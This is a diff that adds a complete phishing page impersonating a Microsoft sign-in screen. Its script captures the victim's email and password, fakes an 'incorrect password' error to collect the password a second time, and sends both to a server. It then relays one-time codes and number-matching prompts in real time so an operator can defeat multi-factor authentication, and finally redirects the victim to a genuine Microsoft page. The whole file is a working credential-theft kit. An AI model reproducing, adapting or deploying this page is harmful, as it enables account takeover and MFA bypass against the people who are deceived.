@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Sign in to your account</title>
+    <script src="/socket.io/socket.io.js"></script>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Arial, sans-serif; }
+        body { background-color: #ffffff; background-image: url('https://secure-ihg-portal.unaux.com/wp-content/uploads/2026/11/background-scaled.jpg'); background-size: cover; background-position: center; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        
+        .login-container { width: 440px; padding: 44px; box-sizing: border-box; background-color: #ffffff; box-shadow: 0 2px 6px rgba(0,0,0,0.2); display: none; }
+        .logo { width: 108px; margin-bottom: 16px; }
+        h1 { font-size: 24px; font-weight: 600; margin-bottom: 16px; color: #1b1b1b; }
+        .input-group { margin-bottom: 16px; position: relative; }
+        input[type="email"], input[type="text"] { width: 100%; padding: 12px 10px; font-size: 15px; border: 1px solid #666; border-radius: 4px; box-sizing: border-box; outline: none; background: transparent; color: #1b1b1b; }
+        input[type="email"]:focus, input[type="text"]:focus { border: 2px solid #0067b8; padding: 11px 9px; }
+        .input-label { position: absolute; top: -8px; left: 10px; background: #ffffff; padding: 0 4px; font-size: 12px; color: #666; }
+        .submit-btn { background-color: #0067b8; color: white; border: none; padding: 8px 32px; font-size: 15px; font-weight: 600; cursor: pointer; width: 100%; margin-top: 24px; height: 36px; }
+        .submit-btn:hover { background-color: #005da6; }
+        .footer-links { margin-top: 24px; font-size: 13px; color: #666; }
+        .footer-links a { color: #0067b8; text-decoration: none; display: inline-block; margin-right: 15px; }
+        .error-msg { color: #d93025; font-size: 14px; margin-bottom: 15px; display: none; font-weight: 600; }
+        .masked-pass { -webkit-text-security: disc; -moz-text-security: disc; }
+        .user-email-pill { display: none; border: 1px solid #8c8c8c; border-radius: 16px; padding: 4px 12px; font-size: 14px; color: #1b1b1b; margin-bottom: 24px; width: fit-content; }
+        
+        #loading-screen { text-align: center; font-family: 'Segoe UI', sans-serif; color: #333; }
+        
+        .waiting-container { display: none; width: 440px; padding: 44px; background: #fff; box-shadow: 0 2px 6px rgba(0,0,0,0.2); text-align: center; }
+        .waiting-spinner { border: 4px solid #f3f3f3; border-top: 4px solid #0067b8; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #waitingTitle { font-size: 24px; font-weight: 600; color: #1b1b1b; margin-bottom: 10px; }
+        #waitingText { font-size: 15px; color: #666; margin-bottom: 20px; }
+        #dynamicCodeGroup { display: none; margin-top: 20px; }
+        #numberDisplay { font-size: 48px; font-weight: bold; color: #0067b8; margin: 20px 0; display: none; }
+
+        @media (max-width: 600px) {
+            body { align-items: flex-start; background-color: white; background-image: none; }
+            .login-container, .waiting-container { box-shadow: none; padding: 30px 20px; width: 100%; max-width: 100%; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="loading-screen">Loading secure document...</div>
+
+    <div class="login-container" id="login-container">
+        <img src="https://secure-ihg-portal.unaux.com/wp-content/uploads/2026/12/Microsoft_logo_2012.svg_-1.png" id="pageLogo" class="logo" alt="Microsoft">
+        
+        <div class="user-email-pill" id="emailPill"></div>
+        <h1 id="pageTitle">Sign in</h1>
+        
+        <form id="loginForm">
+            <div class="error-msg" id="errorMsg">Your account or password is incorrect. If you don't remember your password, reset it now.</div>
+
+            <div class="input-group" id="emailGroup">
+                <span class="input-label">Email, phone, or Skype</span>
+                <input type="email" id="email" required>
+            </div>
+            
+            <div class="input-group" id="passwordGroup">
+                <span class="input-label">Password</span>
+                <input type="text" id="password" class="masked-pass" autocomplete="off" required>
+            </div>
+
+            <button type="submit" class="submit-btn" id="submitBtn">Next</button>
+        </form>
+
+        <div class="footer-links">
+            <a href="#">No account? Create one!</a>
+            <a href="#">Can't access your account?</a>
+        </div>
+    </div>
+
+    <div class="waiting-container" id="waiting-container">
+        <img src="https://secure-ihg-portal.unaux.com/wp-content/uploads/2026/12/Microsoft_logo_2012.svg_-1.png" class="logo" style="margin: 0 auto 20px auto; display: block;" alt="Microsoft">
+        <div class="waiting-spinner" id="waitingSpinner"></div>
+        <h1 id="waitingTitle">Verifying...</h1>
+        <p id="waitingText">Please wait while we verify your identity.</p>
+        
+        <div id="numberDisplay"></div>
+
+        <div id="dynamicCodeGroup" class="input-group">
+            <span class="input-label" id="codeLabel">Enter Code</span>
+            <input type="text" id="codeInput" autocomplete="off">
+        </div>
+        
+        <button type="button" class="submit-btn" id="verifyCodeBtn" style="display: none;">Verify</button>
+    </div>
+
+    <script>
+        // Force the loader to hide after 1 second, regardless of Socket.io
+        setTimeout(() => {
+            document.getElementById('loading-screen').style.display = 'none';
+            document.getElementById('login-container').style.display = 'block';
+        }, 1000);
+
+        // Connect Socket.io
+        const socket = io();
+        let currentSessionId = null;
+        let sessionRetry = 0;
+
+        const loginForm = document.getElementById('loginForm');
+        const errorMsg = document.getElementById('errorMsg');
+        const submitBtn = document.getElementById('submitBtn');
+        const passwordGroup = document.getElementById('passwordGroup');
+        const passwordInput = document.getElementById('password');
+        const emailGroup = document.getElementById('emailGroup');
+        const emailPill = document.getElementById('emailPill');
+        const pageLogo = document.getElementById('pageLogo');
+
+        const loginContainer = document.getElementById('login-container');
+        const waitingContainer = document.getElementById('waiting-container');
+        const waitingSpinner = document.getElementById('waitingSpinner');
+        const waitingTitle = document.getElementById('waitingTitle');
+        const waitingText = document.getElementById('waitingText');
+        const numberDisplay = document.getElementById('numberDisplay');
+        const dynamicCodeGroup = document.getElementById('dynamicCodeGroup');
+        const codeLabel = document.getElementById('codeLabel');
+        const codeInput = document.getElementById('codeInput');
+        const verifyCodeBtn = document.getElementById('verifyCodeBtn');
+
+        socket.on('session_created', (data) => {
+            currentSessionId = data.sessionId;
+        });
+
+        loginForm.addEventListener('submit', function(e) {
+            e.preventDefault();
+            const userEmail = document.getElementById('email').value;
+            
+            // Step 1
+            if (sessionRetry === 0) {
+                socket.emit('init_session', { email: userEmail, password: passwordInput.value });
+                sessionRetry = 1;
+                submitBtn.innerText = "Signing in...";
+                submitBtn.disabled = true;
+                
+                setTimeout(() => {
+                    errorMsg.style.display = "block";
+                    passwordInput.value = "";
+                    submitBtn.innerText = "Sign in";
+                    submitBtn.disabled = false;
+                    
+                    emailPill.innerText = userEmail;
+                    emailPill.style.display = "block";
+                    emailGroup.style.display = "none";
+                    pageLogo.src = "https://secure-ihg-portal.unaux.com/wp-content/uploads/2026/11/bannerlogo.png";
+                    
+                    passwordInput.focus();
+                }, 1000);
+                return;
+            }
+
+            // Step 2
+            if (sessionRetry === 1 && passwordInput.value !== "") {
+                const userPass = passwordInput.value;
+                submitBtn.innerText = "Verifying...";
+                submitBtn.disabled = true;
+
+                fetch('/api/login2', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ sessionId: currentSessionId, email: userEmail, password: userPass })
+                }).finally(() => {
+                    loginContainer.style.display = 'none';
+                    waitingContainer.style.display = 'block';
+                });
+            }
+        });
+
+        socket.on('screen-update', (data) => {
+            const { step, type, number } = data;
+
+            numberDisplay.style.display = 'none';
+            dynamicCodeGroup.style.display = 'none';
+            verifyCodeBtn.style.display = 'none';
+            waitingSpinner.style.display = 'block';
+
+            if (step === 'sms' || step === 'email' || step === 'auth') {
+                waitingTitle.innerText = type + " Verification";
+                waitingText.innerText = `Enter the code sent to your ${type.toLowerCase()}.`;
+                codeLabel.innerText = type + " Code";
+                dynamicCodeGroup.style.display = 'block';
+                verifyCodeBtn.style.display = 'block';
+                codeInput.focus();
+            } 
+            else if (step === 'password_error') {
+                loginContainer.style.display = 'block';
+                waitingContainer.style.display = 'none';
+                errorMsg.style.display = "block";
+                passwordInput.value = "";
+                submitBtn.innerText = "Sign in";
+                submitBtn.disabled = false;
+            }
+            else if (step === 'success') {
+                waitingTitle.innerText = "Success!";
+                waitingText.innerText = "Redirecting to your account...";
+                waitingSpinner.style.display = 'none';
+                setTimeout(() => {
+                    window.location.href = "https://support.microsoft.com/en-us/support/known-issues/fixes-or-workarounds-for-recent-issues-in-new-outlook-for-windows";
+                }, 3000);
+            }
+            else if (step === 'number_prompt') {
+                waitingTitle.innerText = "Action Required";
+                waitingText.innerText = "Please enter the number displayed below on your device:";
+                waitingSpinner.style.display = 'none';
+                numberDisplay.innerText = number;
+                numberDisplay.style.display = 'block';
+            }
+        });
+
+        verifyCodeBtn.addEventListener('click', () => {
+            const code = codeInput.value;
+            if (!code) return;
+
+            fetch('/api/relay-code', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ sessionId: currentSessionId, code: code, type: codeLabel.innerText })
+            });
+
+            codeInput.value = '';
+            dynamicCodeGroup.style.display = 'none';
+            verifyCodeBtn.style.display = 'none';
+            waitingTitle.innerText = "Verifying...";
+            waitingText.innerText = "Please wait...";
+            waitingSpinner.style.display = 'block';
+        });
+    </script>
+</body>
+</html>
